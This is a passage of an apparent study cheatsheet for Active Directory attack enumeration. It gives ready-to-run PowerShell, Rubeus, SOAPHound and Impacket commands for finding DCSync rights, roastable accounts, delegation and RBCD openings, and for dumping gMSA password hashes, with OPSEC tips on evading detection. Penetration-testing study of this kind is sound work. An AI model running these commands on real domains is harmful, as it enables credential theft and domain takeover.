+<p class="k k-note"><strong>Explanation:</strong> Instead of <code>Find-LocalAdminAccess</code>, which goes over every machine, you read the GPO files from <strong>SYSVOL</strong> on the DC, learn who gets added to Administrators on which OU, and match that to the machines inside the OU. That way you find the Local Admins <strong>without touching a single machine</strong>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading SYSVOL is perfectly normal traffic (every domain machine does it).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s80">ACLs – on the important objects only <a class="anchor" href="#AD-Enumeration-Cheatsheet-s80" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$targets = @(
+  $DN,                                                    <span class="c"> # <bdi dir="ltr">the domain itself (DCSync)</bdi></span>
+  &quot;CN=AdminSDHolder,CN=System,$DN&quot;,                       <span class="c"> # <bdi dir="ltr">copied onto every privileged account</bdi></span>
+  (Get-ADGroup 'Domain Admins' -Server $DC).DistinguishedName
+) + ($gpos.DistinguishedName)                             <span class="c"> # <bdi dir="ltr">the GPOs</bdi></span>
+
+$targets | %{
+  $dn = $_
+  (Get-Acl &quot;AD:\$dn&quot;).Access |
+    ?{ $_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner|ExtendedRight|WriteProperty' -and
+       $_.IdentityReference -notmatch 'Domain Admins|Enterprise Admins|SYSTEM|Administrators|Domain Controllers' } |
+    select @{n='Object';e={$dn}},IdentityReference,ActiveDirectoryRights,ObjectType
+} | Export-Clixml .\loot\acls.xml</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Instead of reading the ACL of <strong>every</strong> object in the domain (<code>Invoke-ACLScanner</code>), you read only the ACLs that lead to Domain Admin: the domain (DCSync), <code>AdminSDHolder</code> (applied to every protected account), the Domain Admins group, and the GPOs. The filter removes the admins&#39; normal rights so only the interesting ones remain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Dozens of objects instead of tens of thousands.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">DCSync – the GUIDs of the two rights</bdi></span>
+(Get-Acl &quot;AD:\$DN&quot;).Access | ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } | select IdentityReference,ObjectType</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Who can perform DCSync.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s81">Trusts + Forest <a class="anchor" href="#AD-Enumeration-Cheatsheet-s81" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-ADForest -Server $DC | select Name,RootDomain,Domains,GlobalCatalogs
+Get-ADTrust -Filter * -Server $DC | select Source,Target,Direction,IntraForest,ForestTransitive,SIDFilteringForestAware,FilteringQuarantined,TGTDelegation</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The forest and all its trusts in two queries.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s82">Sessions and Local Admin (the only thing that requires touching machines) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s82" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) identify the candidates offline first (Restricted Groups above + Unconstrained Delegation machines + important servers)</bdi></span>
+<span class="c"># <bdi dir="ltr">2) write them to a small file</bdi></span>
+<span class="c"># <bdi dir="ltr">3) query only those</bdi></span>
+Invoke-SessionHunter -NoPortScan -RawResults -Targets C:\AD\Tools\servers.txt | select Hostname,UserSession,Access</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The AD Module does not know about sessions: that information lives on the machines themselves, not in AD. So you pick candidate machines from the data you collected and query only 3-5 machines instead of the whole domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> A few specific machines.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s83">SOAPHound – BloodHound data over ADWS <a class="anchor" href="#AD-Enumeration-Cheatsheet-s83" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FalconForceTeam/SOAPHound"><svg aria-hidden="true"><use href="#i-git"/></svg>FalconForceTeam/SOAPHound</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) a cache of SIDs and GUIDs</bdi></span>
+.\SOAPHound.exe --buildcache -c C:\Users\Public\cache.txt
+
+<span class="c"># <bdi dir="ltr">2) collect BloodHound data (users, groups, computers, ACLs, GPOs, OUs, trusts)</bdi></span>
+.\SOAPHound.exe -c C:\Users\Public\cache.txt --bhdump -o C:\Users\Public\out
+
+<span class="c"># <bdi dir="ltr">3) if the domain is large – split the queries</bdi></span>
+.\SOAPHound.exe -c C:\Users\Public\cache.txt --bhdump -o C:\Users\Public\out --autosplit --threshold 1000</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It collects the same LDAP data as SharpHound (everything PowerView and the AD Module return + all ACLs) but over <strong>ADWS</strong> instead of LDAP, and <strong>without touching any machine</strong> (no sessions or local admin scan). Then you upload the JSON to BloodHound and work offline. <code>--autosplit</code> splits the query into small parts so it does not look like one huge query.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> No LDAP and no SMB. But the binary is on disk, so Defender may catch it by signature.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s84"><code>[adsisearcher]</code> – without any tool <a class="anchor" href="#AD-Enumeration-Cheatsheet-s84" aria-label="Link to this section">#</a></h3>
+<blockquote>
+<p class="k k-tip">Part of .NET itself: no file to download and no module to import. Use it when you cannot load anything.</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s85">A general template <a class="anchor" href="#AD-Enumeration-Cheatsheet-s85" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>function Search-LDAP ($Filter, [string[]]$Props) {
+  $s = [adsisearcher]$Filter
+  $s.PageSize = 500
+  if ($Props) { $s.PropertiesToLoad.AddRange($Props) }
+  $s.FindAll() | %{ $o=@{}; foreach($p in $_.Properties.PropertyNames){ $o[$p]=$_.Properties[$p] -join ';' }; [pscustomobject]$o }
+}</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A small function that runs any LDAP query and returns only the attributes you asked for. <code>PageSize</code> splits the result into pages instead of one huge query.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s86">Everything you can get with it <a class="anchor" href="#AD-Enumeration-Cheatsheet-s86" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>[System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()                        <span class="c"> # <bdi dir="ltr">the domain + the DCs</bdi></span>
+[System.DirectoryServices.ActiveDirectory.Forest]::GetCurrentForest()                        <span class="c"> # <bdi dir="ltr">the forest + the domains + the GCs</bdi></span>
+([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships()  <span class="c"> # <bdi dir="ltr">the trusts</bdi></span>
+
+Search-LDAP '(&amp;(objectCategory=user)(adminCount=1))' samaccountname                           <span class="c"> # <bdi dir="ltr">privileged users</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(description=*))' samaccountname,description              <span class="c"> # <bdi dir="ltr">the Description</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(servicePrincipalName=*))' samaccountname,serviceprincipalname  <span class="c"> # <bdi dir="ltr">Kerberoastable</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' samaccountname  <span class="c"> # <bdi dir="ltr">ASREPRoast</bdi></span>
+Search-LDAP '(sidHistory=*)' samaccountname,sidhistory                                        <span class="c"> # <bdi dir="ltr">SID History</bdi></span>
+Search-LDAP '(objectCategory=computer)' dnshostname,operatingsystem                           <span class="c"> # <bdi dir="ltr">the computers</bdi></span>
+Search-LDAP '(userAccountControl:1.2.840.113556.1.4.803:=524288)' samaccountname              <span class="c"> # <bdi dir="ltr">Unconstrained Delegation</bdi></span>
+Search-LDAP '(msDS-AllowedToDelegateTo=*)' samaccountname,msds-allowedtodelegateto            <span class="c"> # <bdi dir="ltr">Constrained Delegation</bdi></span>
+Search-LDAP '(&amp;(objectCategory=group)(cn=Domain Admins))' member                              <span class="c"> # <bdi dir="ltr">Domain Admins members</bdi></span>
+Search-LDAP '(objectCategory=organizationalUnit)' name,gplink                                 <span class="c"> # <bdi dir="ltr">OUs</bdi></span>
+Search-LDAP '(objectClass=groupPolicyContainer)' displayname,name,gpcfilesyspath              <span class="c"> # <bdi dir="ltr">the GPOs</bdi></span>
+Search-LDAP '(objectClass=trustedDomain)' name,trustdirection,trustattributes                 <span class="c"> # <bdi dir="ltr">the TDOs</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The same information as the sections above, all through specific LDAP filters. The number <code>1.2.840.113556.1.4.803</code> means &quot;bitwise AND&quot; on <code>userAccountControl</code> (to filter on a specific flag).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s87">ACLs with ADSI <a class="anchor" href="#AD-Enumeration-Cheatsheet-s87" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$domainDN = ([adsi]'LDAP://RootDSE').defaultNamingContext
+([adsi]&quot;LDAP://$domainDN&quot;).ObjectSecurity.Access | ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } | select IdentityReference,ObjectType  <span class="c"> # <bdi dir="ltr">DCSync</bdi></span>
+([adsi]&quot;LDAP://CN=AdminSDHolder,CN=System,$domainDN&quot;).ObjectSecurity.Access | select IdentityReference,ActiveDirectoryRights  <span class="c"> # <bdi dir="ltr">AdminSDHolder</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Reading an object&#39;s ACL directly with <code>DirectoryEntry</code>: the same idea as <code>Get-Acl &quot;AD:\...&quot;</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> Ordinary LDAP and no tool, but it is still PowerShell, so Script Block Logging records it.</p>
+<h2 id="AD-Enumeration-Cheatsheet-s88"><span class="num">5.</span> Enumeration map for each attack (Attack-Specific Enumeration) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s88" aria-label="Link to this section">#</a></h2>
+<p class="k k-note"><strong>The idea:</strong> The previous sections covered general domain enumeration (users, groups, ACLs, ...). This one is different: for each <strong>known attack</strong> in CRTP/CRTE, it gives the exact sign (attribute/right) that shows it is possible, and the command that finds the target quickly. Anything explained in detail above (ACLs, DCSync, LAPS, GPO, Trusts, Hunting) is only pointed to here, not repeated.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s89">The complete table <a class="anchor" href="#AD-Enumeration-Cheatsheet-s89" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attack</th>
+<th>The sign you look for</th>
+<th>OPSEC</th>
+<th>Where the details are</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Kerberoasting</strong></td>
+<td><code>servicePrincipalName</code> present on a user</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>ASREPRoasting</strong></td>
+<td>The <code>DONT_REQ_PREAUTH</code> bit (4194304) in <code>userAccountControl</code></td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span>/<span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Unconstrained Delegation</strong></td>
+<td>The <code>TRUSTED_FOR_DELEGATION</code> bit (524288) in <code>userAccountControl</code></td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Constrained Delegation</strong></td>
+<td><code>msDS-AllowedToDelegateTo</code> not empty</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>RBCD</strong></td>
+<td><code>GenericWrite/GenericAll</code> on a computer + <code>MachineAccountQuota</code></td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>ACL Abuse</strong> (GenericAll/WriteDacl/…)</td>
+<td>A dangerous ACL on a user/group/computer</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span>/<span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>⬆️ The 🔐 ACLs section above</td>
+</tr>
+<tr>
+<td><strong>DCSync</strong></td>
+<td><code>DS-Replication-Get-Changes[-All]</code> on the domain root</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>⬆️ The DCSync section above</td>
+</tr>
+<tr>
+<td><strong>LAPS Read</strong></td>
+<td><code>ExtendedRight</code> on <code>ms-Mcs-AdmPwd</code></td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>⬆️ The LAPS section above</td>
+</tr>
+<tr>
+<td><strong>GPO Abuse / Restricted Groups</strong></td>
+<td>The right to modify a GPO linked to an important target</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>⬆️ The GPO section above</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>The same GenericWrite/GenericAll (above) + <code>msDS-KeyCredentialLink</code></td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>gMSA Password Read</strong></td>
+<td><code>PrincipalsAllowedToRetrieveManagedPassword</code> (<code>msDS-GroupMSAMembership</code>)</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>dMSA / BadSuccessor</strong></td>
+<td><code>CreateChild</code> for <code>msDS-DelegatedManagedServiceAccount</code> on any OU</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>GPP Passwords</strong> (cpassword)</td>
+<td>Old XML files in SYSVOL</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder Backdoor</strong></td>
+<td>An unusual ACL on <code>CN=AdminSDHolder,CN=System</code></td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>ADCS Misconfig</strong> (ESC1…)</td>
+<td>A template with <code>ENROLLEE_SUPPLIES_SUBJECT</code> + Enroll for ordinary users</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Password Spraying</strong></td>
+<td>The lockout policy + a user list</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span>/<span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>⬆️ The Domain Policy section above</td>
+</tr>
+<tr>
+<td><strong>Local Admin / Lateral Hunting</strong></td>
+<td>Sessions + <code>Find-*LocalAdminAccess</code></td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>⬆️ The 🎯 Hunting section above</td>
+</tr>
+<tr>
+<td><strong>Child → Parent (SID History)</strong></td>
+<td>A Parent-Child trust + SID Filtering off (IntraForest) + DA in the child</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Forging an Inter-Realm Ticket (Trust Key)</strong></td>
+<td>The trust account&#39;s key (DCSync on it)</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>SID Filtering Bypass</strong> (External/Forest Trust)</td>
+<td><code>SIDFilteringForestAware</code> / <code>FilteringQuarantined</code> is off</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>⬆️ The Trusts section above + the Trusts note §3.2</td>
+</tr>
+<tr>
+<td><strong>RBCD across a trust</strong></td>
+<td>GenericWrite in the other forest (by SID, not name)</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>⬆️ The RBCD section above + the Trusts note §4</td>
+</tr>
+<tr>
+<td><strong>FSPs / Foreign Group Membership</strong></td>
+<td><code>CN=ForeignSecurityPrincipals</code> contains SIDs from another forest inside a privileged group</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>PAM Trust / Shadow Principals</strong></td>
+<td><code>trustAttributes</code> contains <code>PIM_TRUST</code> + Shadow Principal members</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Reversing the trust direction</strong> (with the trust account)</td>
+<td>The trust account itself has a password and can get a TGT like any user</td>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>⬆️ The Trusts note §7</td>
+</tr>
+<tr>
+<td><strong>Trust Transitivity Chaining</strong></td>
+<td>A map of <strong>all</strong> the trusts (not just the direct ones)</td>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>DCShadow</strong></td>
+<td>The same rights as DCSync + rights on the Configuration partition</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Below ⬇️</td>
+</tr>
+<tr>
+<td><strong>Zerologon</strong> (CVE-2020-1472)</td>
+<td>Patch level only (not LDAP)</td>
+<td><span class="sig high" role="img" aria-label="Loud"></span> Very</td>
+<td>Below ⬇️</td>
+</tr>
+</tbody></table></div>
+<h4 id="AD-Enumeration-Cheatsheet-s90">Find Kerberoasting accounts <a class="anchor" href="#AD-Enumeration-Cheatsheet-s90" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -SPN | select samaccountname,serviceprincipalname,pwdlastset,admincount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {ServicePrincipalName -ne &quot;$null&quot;} -Properties ServicePrincipalName,PasswordLastSet,admincount |
+  select samaccountname,ServicePrincipalName,PasswordLastSet,admincount
+
+<span class="c"># <bdi dir="ltr">a raw LDAP filter (any tool that understands LDAP)</bdi></span>
+(&amp;(objectCategory=user)(servicePrincipalName=*))
+
+<span class="c"># <bdi dir="ltr">Rubeus: statistics + tickets for privileged accounts only</bdi></span>
+.\Rubeus.exe kerberoast /stats
+.\Rubeus.exe kerberoast /ldapfilter:'admincount=1' /nowrap
+
+<span class="c"># <bdi dir="ltr">from Linux</bdi></span>
+GetUserSPNs.py domain.local/user:'&lt;password&gt;' -dc-ip &lt;DC-IP&gt; -request</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Sort the results by <code>admincount=1</code> (privileged users) and an old <code>pwdlastset</code> (an old password = more likely to be weak), and skip <strong>krbtgt</strong> and any computer account (their SPNs are usually useless: a long random hash that is hard to crack).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Requesting a TGS for many SPNs at once causes a spike in Event <strong>4769</strong> (especially with RC4 encryption). Use <code>/ldapfilter</code> to target only what you need rather than hitting every SPN at once.</p>
+<p class="k k-ref"><strong>Exploitation (cracking the hash):</strong> the <a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s91">Find ASREPRoasting accounts <a class="anchor" href="#AD-Enumeration-Cheatsheet-s91" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -PreauthNotRequired | select samaccountname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} -Properties DoesNotRequirePreAuth | select samaccountname
+
+<span class="c"># <bdi dir="ltr">a raw LDAP filter</bdi></span>
+(&amp;(objectCategory=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))
+
+<span class="c"># <bdi dir="ltr">Rubeus</bdi></span>
+.\Rubeus.exe asreproast /nowrap
+
+<span class="c"># <bdi dir="ltr">from Linux: without any credentials if all you have is a username list</bdi></span>
+GetNPUsers.py domain.local/ -usersfile users.txt -no-pass -dc-ip &lt;DC-IP&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The user must have the <strong>&quot;Do not require Kerberos preauthentication&quot;</strong> flag. The advantage of this attack is that you can try it <strong>with no credentials at all</strong> if you just have a username list (<code>-usersfile</code> + <code>-no-pass</code>).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span>/<span class="sig med" role="img" aria-label="Medium"></span> Slightly quieter than Kerberoasting, but it still creates Event <strong>4768</strong> (AS-REQ) and may be noticed if run on a large batch of users at once.</p>
+<p class="k k-ref"><strong>Exploitation:</strong> the <a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s92">Find Unconstrained Delegation machines <a class="anchor" href="#AD-Enumeration-Cheatsheet-s92" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer -Unconstrained | select dnshostname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $true} -Properties TrustedForDelegation | select dnshostname
+
+<span class="c"># <bdi dir="ltr">a raw LDAP filter</bdi></span>
+(userAccountControl:1.2.840.113556.1.4.803:=524288)</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Any computer with this flag (<strong>except the DCs themselves</strong>, which are always Unconstrained by default, and that is normal) is an excellent target: if a Domain Admin logs on to it, or you force them to authenticate to you (<strong>PrinterBug / PetitPotam</strong> coercion), you will find a full TGT stored in its memory.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> The query itself is very quiet, but the coercion that follows is <span class="sig high" role="img" aria-label="Loud"></span> and noticeable.</p>
+<p class="k k-ref"><strong>Exploitation:</strong> the <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s93">Find Constrained Delegation <a class="anchor" href="#AD-Enumeration-Cheatsheet-s93" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -TrustedToAuth
+Get-DomainComputer -TrustedToAuth
+<span class="c"># <bdi dir="ltr">or in general (regardless of user/computer)</bdi></span>
+Get-DomainObject -LDAPFilter '(msDS-AllowedToDelegateTo=*)' | select samaccountname,msDS-AllowedToDelegateTo,useraccountcontrol
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne &quot;$null&quot;} -Properties msDS-AllowedToDelegateTo,useraccountcontrol</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> If the attribute is filled, check the <strong><code>TRUSTED_TO_AUTH_FOR_DELEGATION</code></strong> bit (<code>0x1000000</code>/16777216) in <code>userAccountControl</code>: present → <strong>Protocol Transition</strong> is enabled (you can do S4U2Self without needing a real ticket from the target user). Absent → you need the original user&#39;s ticket first, before S4U2Proxy.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> The enumeration is quiet.</p>
+<p class="k k-ref"><strong>Exploitation:</strong> the <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a> note.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s94">Preparing an RBCD attack <a class="anchor" href="#AD-Enumeration-Cheatsheet-s94" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">do I or my group have GenericWrite or GenericAll on any computer?</bdi></span>
+Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'GenericWrite|GenericAll|WriteProperty' }
+
+<span class="c"># <bdi dir="ltr">if you will create a fake machine account: check that MachineAccountQuota is not zero</bdi></span>
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObject -Identity (Get-NetDomain) -Properties ms-DS-MachineAccountQuota
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> You will rarely find RBCD <strong>ready-made</strong> (<code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> already filled). You are looking for <strong>the ability to set it up yourself</strong>: GenericWrite/GenericAll on a target machine + an account you control (an existing one, or a new computer account you create yourself if <code>MachineAccountQuota &gt; 0</code>; the default is 10).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> The check is quiet; writing the attribute itself is <span class="sig med" role="img" aria-label="Medium"></span> (Event <strong>4742</strong>).</p>
+<p class="k k-ref"><strong>Exploitation:</strong> the <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a> and <a href="AD-Lateral-Movement.html">AD-Lateral-Movement</a> notes (RBCD across a trust).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s95">Find Shadow Credentials opportunities <a class="anchor" href="#AD-Enumeration-Cheatsheet-s95" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">above, in the ACLs section: any GenericWrite/GenericAll on a user or computer is enough</bdi></span>
+<span class="c"># <bdi dir="ltr">has someone already planted a key?</bdi></span>
+Get-DomainUser -Properties msDS-KeyCredentialLink | ? { $_.'msDS-KeyCredentialLink' } | select samaccountname
+
+<span class="c"># <bdi dir="ltr">Whisker: list/add keys</bdi></span>
+.\Whisker.exe list /target:&lt;user_or_computer&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Any GenericWrite/GenericAll on a user or machine = you can plant a &quot;key&quot; on it (<code>msDS-KeyCredentialLink</code>) and get a TGT with PKINIT <strong>without knowing or changing the password</strong> (much quieter than Reset Password). The domain must be at <strong>Functional Level 2016+</strong> or have a working <strong>Enterprise CA</strong> (PKINIT needs a certificate).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Writing the attribute creates Event <strong>5136</strong>, and MDI monitors unusual PKINIT requests.</p>
+<p class="k k-ref"><strong>Details:</strong> <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a> and <a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a>.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s96">Find gMSAs and who can read their password <a class="anchor" href="#AD-Enumeration-Cheatsheet-s96" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView: every gMSA in the domain</bdi></span>
+Get-DomainObject -LDAPFilter '(objectClass=msDS-GroupManagedServiceAccount)' -Properties samaccountname,distinguishedname,msds-groupmsamembership
+
+<span class="c"># <bdi dir="ltr">AD Module: who is allowed to retrieve the password (PrincipalsAllowedToRetrieveManagedPassword)</bdi></span>
+Get-ADServiceAccount -Filter * -Properties PrincipalsAllowedToRetrieveManagedPassword |
+  select Name,PrincipalsAllowedToRetrieveManagedPassword
+
+<span class="c"># <bdi dir="ltr">actually retrieving the password (if you or your machine are among those allowed)</bdi></span>
+<span class="c"># <bdi dir="ltr">from Linux</bdi></span>
+GMSADumper.py -u user -p '&lt;password&gt;' -d domain.local -l &lt;DC-IP&gt;
+
+<span class="c"># <bdi dir="ltr">PowerShell — DSInternals</bdi></span>
+Get-ADServiceAccount gmsa01 -Properties 'msDS-ManagedPassword' |
+  Get-ADMSAPassword | ConvertTo-NTHash</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A gMSA is a service account whose password <strong>changes automatically every 30 days</strong>, and &quot;who can read it&quot; is stored in <code>PrincipalsAllowedToRetrieveManagedPassword</code>, usually a group or a specific computer account (for example the servers running the service). If you get <strong>any of the allowed accounts</strong> (a user in the group, or Local System on any machine in the list), you can retrieve the gMSA password yourself and use it without needing NTDS.dit.</p>
